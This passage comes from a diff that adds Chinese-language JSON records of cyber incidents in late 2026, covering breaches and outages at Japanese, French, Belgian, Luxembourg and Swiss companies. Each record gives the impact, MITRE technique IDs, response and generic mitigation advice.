+      "summary": "日本方便面与食品巨头东洋水产株式会社（Maruchan）于 2026 年 12 月 24 日发布官方致歉公告，披露其委托株式会社 Alpha（アルファ）运营的营销活动服务器于 12 月 16 日遭第三者利用系统漏洞入侵。虽然公司第一时间彻底关闭涉事服务器，但后续调查证实中奖者未使用的「QUO Card Pay」电子礼券代码遭窃并被部分盗刷，且活动报名者姓名、电话、住址、邮箱及 LINE ID 确认外泄。",
+      "response_actions": "1. 12 月 16 日立即彻底关停（Shutdown）涉事活动服务器以防损失扩大，并暂停进行中的相关营销活动；\n2. 联合 Alpha 及外部安全专业机构核查受影响活动完整清单、修复漏洞并准备在安全验证后重启。",
+      "mitigation": "1. 提醒活动参与者严防冒充东洋水产或活动事务局索要银行账户、密码及验证码的虚假 LINE/短信/邮件；\n2. 对营销活动系统中的未核销电子礼券码采用动态签发与防批量导出控制。",
+      "official_url": "https://www.maruchan.co.jp/news_topics/entry/2026/12/post_20211226.html",
+      "references": [
+        "https://www.maruchan.co.jp/news_topics/entry/2026/12/post_20211226.html"
+      ],
+      "incident_date": "2026-12-16",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "东洋水产公告委托方服务器 12 月 16 日遭漏洞入侵致礼券盗刷及个资外泄",
+          "detail": "确认「QUO Card Pay」未用兑换码被盗刷且应募者姓名/电话/LINE ID 等外泄，未收集信用卡信息，涉事服务器已彻底停机。",
+          "source_url": "https://www.maruchan.co.jp/news_topics/entry/2026/12/post_20211226.html"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-JREAST-JP",
+      "title": "日本 JR 东日本荷物输送预约服务遭未授权访问，513 名会员资料外泄并暂停预约",
+      "victim": "东日本旅客铁道株式会社（JR 东日本 / JR East）",
+      "industry": "铁路运输与行李货运物流",
+      "industry_category": "TRANSPORT_AVIATION",
+      "region": "亚太（日本）",
+      "region_group": "APAC",
+      "country_codes": [
+        "JP"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "MEDIUM",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "官方及媒体通报未见 AI 攻击工具信号。",
+      "loss_level": "MINOR",
+      "loss_estimate": "513 名个人行李货运预约会员姓名与邮箱外泄，在线预约、查询及改退功能暂停（现场业务仍可用）",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "2026 年 12 月 18 日及 20 日，个人面向行李运输预约平台「JR 东日本荷物输送综合预约服务」检测到第三者未授权访问。",
+      "mitre_ttps": "T1190, T1530",
+      "impact_scope": "1. 513 名会员的姓名与电子邮箱地址外泄；\n2. 用于登录的「JRE ID」及信用卡信息未发现泄露；\n3.「はこビュン Quick」、当日酒店配送及行李暂存 3 项服务的新增、查询、变更与取消在线功能全部暂停（无需预约仍可线下使用）。",
+      "iocs": "1. 官方公告暂未公布入侵源 IP 或技术指标（待披露）。",
+      "detection_and_hunting": "1. 审计预约系统 Web 后端在 12 月 18 日及 20 日的未授权查询会话日志；\n2. 监测针对涉事 513 名旅客邮箱的仿冒 JR 东日本订单欺诈邮件。",
+      "summary": "2026 年 12 月 23 日，日本东日本旅客铁道株式会社（JR 东日本）通报其面向个人客户的「JR 东日本荷物输送综合预约服务」于 12 月 18 日及 20 日两度遭遇第三者未授权访问，确认 513 名会员的姓名与电子邮箱地址外泄（JRE ID 及信用卡信息未外泄）。JR 东日本已紧急暂停该在线预约门户的新增与改退功能并陆续邮件通知受害会员。",
+      "response_actions": "1. 紧急暂停「JR 东日本荷物输送综合预约服务」在线预约、查询与改退功能以遏制风险；\n2. 保留线下免预约及凭历史确认邮件核销使用服务，并向 513 名受影响会员逐一电邮通报。",
+      "mitigation": "1. 对独立子预约站点统一接入 JRE ID 鉴权网关审计并修补非授权查询接口；\n2. 提醒受影响旅客防范假冒 JR 行李配送的钓鱼联络。",
+      "official_url": "https://www.logi-today.com/1035604",
+      "references": [
+        "https://www.logi-today.com/1035604"
+      ],
+      "incident_date": "2026-12-18",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "JR 东日本公告行李运输预约网站遭入侵致 513 人姓名邮箱外泄并暂停预约服务",
+          "detail": "12 月 18 日与 20 日发现未授权访问，JRE ID 及信用卡未泄露，在线预约门户暂停。",
+          "source_url": "https://www.logi-today.com/1035604"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-DINOS-JP",
+      "title": "日本 dinos「富士电视花礼网」系统遭入侵全面停服，已出现冒名钓鱼邮件",
+      "victim": "株式会社 dinos（「フジテレビフラワーネット」系统）",
+      "industry": "电子商务与鲜花配送网络",
+      "industry_category": "RETAIL_COMMERCE",
+      "region": "亚太（日本）",
+      "region_group": "APAC",
+      "country_codes": [
+        "JP"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "ONGOING",
+      "is_active_threat": true,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "官方公告未见 AI 手段使用信息。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "在线商城（含企业专版）与加盟花店接单系统全面停服且恢复时间未定；客户个资恐外泄，已出现冒名引导加 LINE 的钓鱼邮件",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "2026 年 12 月 17 日株式会社 dinos 检测到其运营的「富士电视花礼网（フジテレビフラワーネット）」系统遭遇第三者未授权访问，具体漏洞细节正联合外部机构调查。",
+      "mitre_ttps": "T1190, T1530, T1566",
+      "impact_scope": "1. 面向个人与法人的网上商城（fujitv-flower.net）以及加盟花店使用的订购系统全面停服，重启时间未定；\n2. 系统内保管的客户个人信息存在泄露风险（系统未保存信用卡信息）；\n3. 已观测到大量冒充 dinos 发送“定期购入结算确认”并诱导添加 LINE 联系的钓鱼邮件。",
+      "iocs": "1. 截至公开披露暂未公布入侵源 IP 或钓鱼域名 IOC（待披露）。",
+      "detection_and_hunting": "1. 排查「花礼网」商城及加盟店受订发注系统的入侵点与历史数据库导出记录；\n2. 监测仿冒 dinos 要求结算确认或跳转 LINE 客服的钓鱼活动。",
+      "summary": "2026 年 12 月 24 日，日本电商企业株式会社 dinos 正式发布公告，披露其运营的鲜花配送平台「富士电视花礼网（フジテレビフラワーネット）」于 12 月 17 日检出第三者未授权访问。公司当日即全面关停个人商城、企业商城及加盟店接单系统（恢复时间未定）并向日本个保委提交速报；官方同时警告目前已出现大量冒充 dinos 以“定期购入结算确认”为名诱导添加 LINE 的钓鱼邮件。",
+      "response_actions": "1. 12 月 17 日检出入侵后立即关停花礼网线上商城及加盟店系统；\n2. 联合外部安全专家展开原因与泄露范围调查，并向日本个人信息保护委员会（PPC）提交速报。",
+      "mitigation": "1. 明确声明绝不以邮件或电话索要密码及诱导加 LINE 确认付款，提醒顾客切勿点击可疑链接；\n2. 完成外部安全评估与加盟系统加固前保持全系统下线隔离。",
+      "official_url": "https://dinos-corp.co.jp/whatsnew/2026/12/post-63.html",
+      "references": [
+        "https://dinos-corp.co.jp/whatsnew/2026/12/post-63.html"
+      ],
+      "incident_date": "2026-12-17",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "DISCLOSED",
+          "title": "dinos 公告花礼网系统 12 月 17 日遭入侵停服并警告冒名 LINE 钓鱼",
+          "detail": "全面停止个人/法人商城与加盟店订购系统，已向个保委提交速报，确认系统不留存信用卡号。",
+          "source_url": "https://dinos-corp.co.jp/whatsnew/2026/12/post-63.html"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-ONAMAE-DC-JP",
+      "title": "日本 GMO 因未授权访问安全隐患宣布关停「お名前.com 桌面云」VPS 服务且原则不返还数据",
+      "victim": "GMO インターネット株式会社（Onamae.com Desktop Cloud / お名前.com デスクトップクラウド）",
+      "industry": "外汇交易专用云主机与 VPS 服务",
+      "industry_category": "TECH_CLOUD",
+      "region": "亚太（日本）",
+      "region_group": "APAC",
+      "country_codes": [
+        "JP"
+      ],
+      "incident_type": "OTHER",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "事件源于 10 月未授权访问及恶意程序植入隐患引发永久停服决策，未见 AI 使用信号。",
+      "loss_level": "MAJOR",
+      "loss_estimate": "外汇自动交易专用 VPS 服务永久终止运营，用户服务器内数据原则上不予返还，且此前涉关联 FX 账户异常交易索赔",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "「お名前.com 桌面云」于 10 月 20 日遭未授权访问并被植入恶意程序后陆续停服，经持续评估后 GMO 于 12 月 24 日以客户安全最优先为由决定彻底终止该产品线（另同期お名前.com 租用主机亦于 12 月 21–22 日再现入侵）。",
+      "mitre_ttps": "T1190, T1505, T1489",
+      "impact_scope": "1. 外汇自动交易（FX）专用 VPS 产品「お名前.com デスクトップクラウド」宣布正式终止服务；\n2. 为防止恶意代码残留扩散，服务器内部用户数据原则上不予返还；\n3. 申请迁移的用户获免费提供 6 个月 ConoHa byGMO「Windows Server RDS」替代方案。",
+      "iocs": "1. 媒体报道暂未公布桌面云遗留恶意程序样本哈希或 C2 域名（待披露）。",
+      "detection_and_hunting": "1. 对曾从桌面云下载至本地的历史文件执行全盘杀毒与行为扫描；\n2. 审计关联 FX 交易平台 API 密钥与登录凭据是否曾存放于受影响 VPS 中并全量吊销。",
+      "summary": "2026 年 12 月 24 日，日本 GMO 互联网正式宣布永久终止外汇自动交易专用 VPS 服务「お名前.com デスクトップクラウド」。该服务自 10 月 20 日遭未授权访问与恶意程序植入而停摆并引发 FX 账户盗刷赔偿风波后，GMO 基于安全最优先原则决定彻底下线该产品，且服务器内用户数据原则上不予返还，同时自 24 日起向申请用户提供 6 个月免费的 ConoHa Windows Server RDS 替代方案。",
+      "response_actions": "1. 12 月 24 日正式公告终止「お名前.com デスクトップクラウド」运营并实施服务器数据封存不予返还；\n2. 向受影响租户免费提供 6 个月 ConoHa byGMO「Windows Server RDS」替代主机并指导解约流程。",
+      "mitigation": "1. 敦促曾下载桌面云数据的用户执行全盘反病毒扫描并更换所有关联 FX 券商及交易工具密码；\n2. 审计同品牌旗下租用主机（12 月 21–22 日再现入侵）的共享虚拟化隔离安全。",
+      "official_url": "https://internet.watch.impress.co.jp/docs/news/2167862.html",
+      "references": [
+        "https://internet.watch.impress.co.jp/docs/news/2167862.html"
+      ],
+      "incident_date": "2026-10-20",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "CONTAINED",
+          "title": "GMO 宣布永久关停「お名前.com 桌面云」且服务器数据原则上不予返还",
+          "detail": "因 10 月未授权访问风险决定停服，为申请用户提供 6 个月免费 ConoHa Windows Server RDS 替代服务。",
+          "source_url": "https://internet.watch.impress.co.jp/docs/news/2167862.html"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-ISAUTIER-FR",
+      "title": "法国酒企 Groupe Isautier 遭内部账号冒用入侵并收勒索要求，确认数 GB 数据被窃",
+      "victim": "Groupe Isautier（法国留尼汪岛圣皮埃尔历史酒业集团）",
+      "industry": "酒类酿造与食品制造",
+      "industry_category": "MANUFACTURING",
+      "region": "欧洲（法国留尼汪岛）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "FR"
+      ],
+      "incident_type": "RANSOMWARE",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": true,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "事件系内部账号被冒用侵入服务器，报道未见 AI 手段披露。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "确认数 GB 企业内部服务器数据遭未授权复制，并收到赎金勒索；工业生产维持运转，内部系统 12 月 21 日恢复",
+      "attack_method": "CREDENTIAL_ABUSE",
+      "attack_vector": "2026 年 12 月 18 日攻击者冒用一个内部账户侵入 Groupe Isautier 服务器，下载数 GB 数据并向企业发出勒索赎金要求。",
+      "mitre_ttps": "T1078, T1530, T1567",
+      "impact_scope": "1. 内部服务器确认有数 GB 数据遭未授权复制窃取，具体数据类型与波及人员正待取证确定；\n2. 工业生产在袭击期间得以维持，内部 IT 服务已于 12 月 21 日恢复运行且未现重大商业损失。",
+      "iocs": "1. 官方及法媒暂未公布勒索组织名称、勒索信或入侵源 IP（待披露）。",
+      "detection_and_hunting": "1. 审计被盗内部账户的登录源 IP、特权变更及 12 月 18 日服务器数据外传流水；\n2. 核查暗网与地下市场是否出现 Isautier 泄露文件包。",
+      "summary": "法国留尼汪岛知名朗姆酒生产企业 Groupe Isautier 于 2026 年 12 月 24 日发布官方声明确认，公司于 12 月 18 日遭遇内部账号冒用网络入侵并收到勒索要求，攻击者从服务器复制了数 GB 内部数据。尽管工业生产未中断且内部系统已于 12 月 21 日恢复，公司已向宪兵队报案并由法国反网络犯罪办公室（OFAC）立案侦查，同时开始通知可能受影响的个人。",
+      "response_actions": "1. 隔离并恢复内部 IT 服务（12 月 21 日复工），启动技术鉴识确定失窃数据明细；\n2. 向法国宪兵队报案并移交法国反网络犯罪办公室（OFAC）立案调查，着手通知潜在受影响人员。",
+      "mitigation": "1. 全量轮换内部高权与远程接入账号密码并启用强多因素认证；\n2. 提醒员工及合作方谨防利用失窃商业文件发起的商业邮件诈骗（BEC）。",
+      "official_url": "https://gladiacteur.com/isautier-confirme-le-vol-de-plusieurs-gigaoctets-de-donnees/",
+      "references": [
+        "https://gladiacteur.com/isautier-confirme-le-vol-de-plusieurs-gigaoctets-de-donnees/"
+      ],
+      "incident_date": "2026-12-18",
+      "disclosed_date": "2026-12-24",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "CONFIRMED",
+          "title": "Groupe Isautier 官方声明确认数 GB 数据被未授权复制并由 OFAC 立案调查",
+          "detail": "确认 12 月 18 日内部账号被盗用入侵且收到勒索信息，内部服务 21 日已恢复，正通知相关方。",
+          "source_url": "https://gladiacteur.com/isautier-confirme-le-vol-de-plusieurs-gigaoctets-de-donnees/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-TOTALENERGIES-BE",
+      "title": "TotalEnergies 比利时电力天然气子公司客户门户遭未授权访问，在线门户与 App 紧急关停",
+      "victim": "TotalEnergies Power & Gas Belgium（法国能源巨头 TotalEnergies SE 比利时子公司）",
+      "industry": "电力与天然气能源供应",
+      "industry_category": "ENERGY_UTILITIES",
+      "region": "欧洲（比利时子公司 / 法国总部）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "FR"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "ONGOING",
+      "is_active_threat": true,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "事件通报暂未见 AI 攻击手段披露。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "比利时线上客户门户及 Power & Gas 手机应用暂停服务，客户姓名、邮箱及内部客户编号存在暴露风险",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "2026 年 12 月 23 日 TotalEnergies 比利时电力与天然气子公司检测到客户门户遭外部未授权访问，客户资料可能已被查阅。",
+      "mitre_ttps": "T1190, T1530",
+      "impact_scope": "1. 在线客户门户与 Power & Gas 移动应用全部预防性下线停服（电话客服中心维持正常）；\n2. 潜在外泄信息包括比利时客户姓名、电子邮件地址及内部客户参考编号（références internes）。",
+      "iocs": "1. 官方通报暂未公布入侵源 IP 或技术指标（待披露）。",
+      "detection_and_hunting": "1. 审计比利时客户门户与移动 App 后台 API 在 12 月 23 日前后的未授权资料遍历记录；\n2. 排查 TotalEnergies 欧洲其他区域门户同源组件隐患。",
+      "summary": "2026 年 12 月 23 日至 24 日，法国能源巨头 TotalEnergies 旗下负责比利时电力与天然气供应的子公司 TotalEnergies Power & Gas Belgium 检测到客户门户遭遇未授权访问，可能暴露客户姓名、邮箱及内部客户编号。为防止影响扩大，公司立即下线在线客户门户及 Power & Gas 移动应用（保留电话客服），同时向监管机构通报并警示用户严防虚假账单或钓鱼欺诈。",
+      "response_actions": "1. 12 月 23 日侦测入侵后立即切断线上客户门户与 Power & Gas 手机应用访问；\n2. 启动内部调查、向相关监管机构申报并主动发信通知比利时客户。",
+      "mitigation": "1. 提醒比利时用户警惕利用真实姓名与客户编号伪造的虚假电费/燃气账单邮件、来电或汇款要求；\n2. 完成门户安全审查与接口鉴权加固后再分批恢复上线。",
+      "official_url": "https://gladiacteur.com/totalenergies-ferme-son-portail-clients-belge-apres-une-cyberattaque/",
+      "references": [
+        "https://gladiacteur.com/totalenergies-ferme-son-portail-clients-belge-apres-une-cyberattaque/"
+      ],
+      "incident_date": "2026-12-23",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "DISCLOSED",
+          "title": "TotalEnergies 比利时子公司发现客户门户遭入侵并紧急下线门户与 App",
+          "detail": "确认客户姓名、邮箱与内部客户编号面临访问暴露风险，已通报监管并警示账单钓鱼。",
+          "source_url": "https://gladiacteur.com/totalenergies-ferme-son-portail-clients-belge-apres-une-cyberattaque/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-ZENFACTURE-BE",
+      "title": "比利时发票 SaaS 平台 ZenFacture 因 IT 服务商遭入侵停服，客户银行账号与商贸资料恐暴露",
+      "victim": "ZenFacture（Cashaca Software 旗下比利时中小企业电子发票平台）",
+      "industry": "财税发票与商业管理 SaaS",
+      "industry_category": "TECH_CLOUD",
+      "region": "欧洲（比利时）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "BE"
+      ],
+      "incident_type": "SUPPLY_CHAIN",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "ONGOING",
+      "is_active_threat": true,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": true,
+      "ai_used": "NONE",
+      "ai_usage_detail": "通报内容未见 AI 技术参与信号。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "面向比利时中小企业及自由职业者的 SaaS 发票平台下线停服，客户公司注册号、银行账户信息及上下游商贸往来资料恐外泄",
+      "attack_method": "SUPPLY_CHAIN",
+      "attack_vector": "12 月 21 日 ZenFacture 旗下一家外部 IT 服务商系统发现遭未授权访问，平台随后预防性将自有业务系统整体下线排查。",
+      "mitre_ttps": "T1199, T1530",
+      "impact_scope": "1. 平台全体服务因安全隔离措施中断停服，波及正值比利时 Peppol 电子发票合规过渡期的中小企业日常开票；\n2. 潜在暴露企业用户的公司注册号、银行账户资料（IBAN）、客户及供应商名单以及商务联系邮箱。",
+      "iocs": "1. 公开通知暂未披露涉事外部服务商名称及攻击源 IP（待披露）。",
+      "detection_and_hunting": "1. 审计涉事外包 IT 商对 ZenFacture 生产库及备份的跨区权限与导出日志；\n2. 核查客户收到冒名变更供应商收款银行账号（BEC）的欺诈发票邮件。",
+      "summary": "法媒与比利时技术社区 12 月 22–24 日披露，比利时电子发票及商业管理软件 ZenFacture 因外部 IT 服务商系统于 12 月 21 日发现遭未授权访问，已预防性将全平台下线停服，并向比利时数据保护局（APD）通报。事件可能暴露中小企业用户的公司注册号、银行账户资料、商业伙伴名单及商务邮箱，极易引发虚假变更收款账号的发票诈骗。",
+      "response_actions": "1. 12 月 21 日起预防性切断并下线 ZenFacture 业务系统开展入侵范围排查；\n2. 依据法规向比利时数据保护局（APD）提交通报并通知平台企业用户。",
+      "mitigation": "1. 提醒比利时客户严格通过电话二次核验任何供应商“变更收款银行账户”的邮件通知，防范 BEC 资金转移；\n2. 收紧对外部运维服务商的最小权限及多因素认证边界。",
+      "official_url": "https://gladiacteur.com/zenfacture-suspend-ses-services-apres-une-cyberattaque-en-belgique/",
+      "references": [
+        "https://gladiacteur.com/zenfacture-suspend-ses-services-apres-une-cyberattaque-en-belgique/"
+      ],
+      "incident_date": "2026-12-21",
+      "disclosed_date": "2026-12-22",
+      "timeline": [
+        {
+          "event_date": "2026-12-24",
+          "event_type": "UPDATE",
+          "title": "法媒汇总披露 ZenFacture 停服及银行账户暴露引发发票诈骗风险",
+          "detail": "确认服务因 12 月 21 日外部 IT 服务商入侵而持续下线，已申报比利时 APD。",
+          "source_url": "https://gladiacteur.com/zenfacture-suspend-ses-services-apres-une-cyberattaque-en-belgique/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261223-BGLBNP-LU",
+      "title": "卢森堡 BGL BNP Paribas 检出异常连接预防性关闭官网与手机银行，波及 WERO 转账",
+      "victim": "BGL BNP Paribas S.A.（卢森堡大型商业银行）",
+      "industry": "商业银行与零售支付",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "欧洲（卢森堡）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "LU"
+      ],
+      "incident_type": "OTHER",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "银行通报为预防性应对异常登录连接，报道另提及欧洲央行对金融业整体 AI 威胁趋势警示。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "12 月 22 日晚间官网与手机银行全面停服至 23 日陆续恢复，并连带拖累 WERO 转账及邻近银行 Spuerkeess 出现 30 分钟拥堵缓慢",
+      "attack_method": "UNKNOWN",
+      "attack_vector": "12 月 22 日下午至晚间银行系统监测到「异常连接行为（connexions inhabituelles）」，银行随后预防性切断网上银行及手机银行访问（官方暂未正式定性为已失陷网络攻击）。",
+      "mitre_ttps": "T1078, T1498",
+      "impact_scope": "1. BGL BNP Paribas 官网、网上银行及手机银行 App 12 月 22 日晚间暂停，23 日桌面端率先部分恢复、移动端逐步恢复；\n2. 客户使用欧洲即时支付应用 WERO 资金划转受阻；\n3. 因大量失败转账重试请求涌入，连带造成卢森堡国有储蓄银行 Spuerkeess 23 日早间系统拥堵约 30 分钟。",
+      "iocs": "1. 银行公告暂未公布异常连接源 IP 或特征（待披露）。",
+      "detection_and_hunting": "1. 审计 12 月 22 日异常并发连接与账户登录尝试特征，排查自动化凭据撞库或异常网关扫描；\n2. 协调银行间即时支付网关（WERO）熔断机制以防单行停摆引发跨行拥堵。",
+      "summary": "2026 年 12 月 22 日晚间，卢森堡主要银行 BGL BNP Paribas 证实因检测到「异常连接行为」，作为预防性保护措施暂时全面关闭官网及手机银行 App，导致大量客户无法查账且 WERO 即时转账失效，甚至因未完成转账反复重试造成本地另一家银行 Spuerkeess 次日早间出现约 30 分钟系统放缓。截至 23 日，官网桌面端已部分恢复且移动端正在复工，卢森堡政府同步提醒民众准备满足 72 小时需求的现金。",
+      "response_actions": "1. 12 月 22 日晚发现异常连接后预防性下线网上银行及手机银行 App；\n2. 技术团队连夜处置后于 23 日分批恢复桌面网页与移动 App 访问，Spuerkeess 同步缓解拥堵。",
+      "mitigation": "1. 遵循卢森堡及欧洲央行应急建议，保有适当应急现金并启用抗自动化凭据填充网关策略；\n2. 对跨行支付接口（WERO）实施失败重试退避限流。",
+      "official_url": "https://gladiacteur.com/bgl-bnp-paribas-suspend-son-site-et-son-application-au-luxembourg/",
+      "references": [
+        "https://gladiacteur.com/bgl-bnp-paribas-suspend-son-site-et-son-application-au-luxembourg/"
+      ],
+      "incident_date": "2026-12-22",
+      "disclosed_date": "2026-12-23",
+      "timeline": [
+        {
+          "event_date": "2026-12-23",
+          "event_type": "CONTAINED",
+          "title": "BGL BNP Paribas 部分恢复网页网银服务，连带 Spuerkeess 30 分钟拥堵已解除",
+          "detail": "12 月 22 日晚因异常连接预防性下线官网与手机银行并影响 WERO 转账，23 日桌面端逐步恢复。",
+          "source_url": "https://gladiacteur.com/bgl-bnp-paribas-suspend-son-site-et-son-application-au-luxembourg/"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261222-VAUDOISE-CH",
+      "title": "瑞士沃州保险（Vaudoise Assurances）遭黑客利用 AI 代理窃取客户及理赔资料",
+      "victim": "La Vaudoise Assurances（瑞士沃州保险公司）",
+      "industry": "财产与人寿保险",
+      "industry_category": "FINANCE_CRYPTO",
+      "region": "欧洲（瑞士）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "CH"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "待归因",
+      "severity": "HIGH",
+      "status": "CONTAINED",
+      "is_active_threat": false,
+      "data_leaked": true,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "CONFIRMED",
+      "ai_usage_detail": "保险公司官方公报明确证实：网络犯罪分子通过与系统相连的应用程序部署了人工智能代理（AI Agents）自动化提取个人与理赔数据。",
+      "loss_level": "MODERATE",
+      "loss_estimate": "客户与索赔受害方联络信息、保单持有人编号及部分理赔申报数据被窃，已逐一寄发实体信函通知",
+      "attack_method": "AI_DRIVEN",
+      "attack_vector": "2026 年 12 月 10 日攻击者通过与沃州保险系统相连的某个应用程序，利用人工智能代理（AI Agents）自动化提取客户及理赔相关个人数据。",
+      "mitre_ttps": "T1190, T1530, T1005",
+      "impact_scope": "1. 被窃数据主要为客户及涉赔人员姓名、住址、邮箱、电话、出生日期及保单持有人编号（numéro du preneur d'assurance）；\n2. 另有少量理赔申报单（déclarations de sinistres）数据遭窃；\n3. 确认客户门户登录密码未遭窃取。",
+      "iocs": "1. 官方公告暂未公布涉事连接应用名称及攻击源 IP（待披露）。",
+      "detection_and_hunting": "1. 审计与保险核心系统对接的所有外部/集成应用的自动化高频 API 遍历与 AI 代理特征流量；\n2. 加强利用真实保单号实施的冒充保险理赔诈骗监测。",
+      "summary": "2026 年 12 月 22 日下午（23 日法瑞媒体广泛转载），瑞士沃州保险（La Vaudoise Assurances）发布公报确认于 12 月 10 日遭遇网络攻击，攻击者利用人工智能代理（AI Agents）通过关联应用程序窃取客户与被保险人联络资料（姓名、住址、电邮、电话、生日、保单号）以及少量理赔申报数据，客户区密码未失窃。公司发现后立即禁用受波及系统访问权限、向主管当局报备并寄函通知受影响人员。",
+      "response_actions": "1. 发现窃密后立即关闭受影响系统访问权限防止进一步提取并启动全面取证与系统加固；\n2. 向瑞士主管监管机构正式申报，并通过实体信件通知理赔资料受波及的个人。",
+      "mitigation": "1. 提醒投保人严防利用真实保单号要求向新银行账户汇款或索要验证码的钓鱼电话/邮件；\n2. 对核心保险集成应用接口实施行为速率限制与反自动化 AI 代理抓取检测。",
+      "official_url": "https://www.watson.ch/fr/suisse/vaud/582894267-la-vaudoise-assurances-a-ete-victime-d-une-cyberattaque",
+      "references": [
+        "https://www.watson.ch/fr/suisse/vaud/582894267-la-vaudoise-assurances-a-ete-victime-d-une-cyberattaque",
+        "https://fr.tradingview.com/news/eqs:ab582ca3eb858:0/"
+      ],
+      "incident_date": "2026-12-10",
+      "disclosed_date": "2026-12-22",
+      "timeline": [
+        {
+          "event_date": "2026-12-22",
+          "event_type": "DISCLOSED",
+          "title": "沃州保险公报证实 12 月 10 日遭 AI 代理入侵窃取客户及部分理赔数据",
+          "detail": "确认客户门户密码未失窃，已切断涉事连接应用访问并向主管当局申报及寄函通知受影响者。",
+          "source_url": "https://www.watson.ch/fr/suisse/vaud/582894267-la-vaudoise-assurances-a-ete-victime-d-une-cyberattaque"
+        }
+      ]
+    },
+    {
+      "incident_id": "INC-20261224-MATY-FR",
+      "title": "法国珠宝商 MATY 疑遭黑客 Chimera 兜售近 198 万名客户资料（单方宣称待核实）",
+      "victim": "MATY（法国贝桑松珠宝钟表零售商 maty.com）",
+      "industry": "珠宝首饰与钟表零售电商",
+      "industry_category": "RETAIL_COMMERCE",
+      "region": "欧洲（法国）",
+      "region_group": "EUROPE",
+      "country_codes": [
+        "FR"
+      ],
+      "incident_type": "DATA_BREACH",
+      "threat_actor": "Chimera",
+      "severity": "HIGH",
+      "status": "DISPUTED",
+      "is_active_threat": false,
+      "data_leaked": false,
+      "ransom_demanded": false,
+      "supply_chain_impact": false,
+      "ai_used": "NONE",
+      "ai_usage_detail": "地下论坛贩售帖与法媒报道未见 AI 手段提及。",
+      "loss_level": "NONE_OR_UNKNOWN",
+      "loss_estimate": "卖家单方宣称兜售 1.12GB JSONL 库（2,028,872 条记录，涉约 1,981,291 人），企业官方尚未确认",
+      "attack_method": "VULN_EXPLOIT",
+      "attack_vector": "法国媒体援引消息称可能源于 MATY 某 API 接口漏洞导致数据被提取，代号「Chimera」的攻击者于 12 月 24 日在地下论坛公开挂售，目前企业尚未公开证实。",
+      "mitre_ttps": "T1190, T1530",
+      "impact_scope": "1. 卖家单方宣称含约 198 万人的姓名、生日、176 万个邮箱、174 万个电话及 138 万个邮寄地址与营销偏好；\n2. 截至 12 月 24 日 MATY 官方尚未发布证实公告，实际真伪待核验。",
+      "iocs": "1. 宣称关联域名：maty[.]com（未确认实际入侵源 IOC）。",
+      "detection_and_hunting": "1. 核查 maty[.]com 全部对外 API 鉴权及客户档案批量遍历导出日志；\n2. 监测针对法国珠宝客户的订单配送或退款钓鱼。",
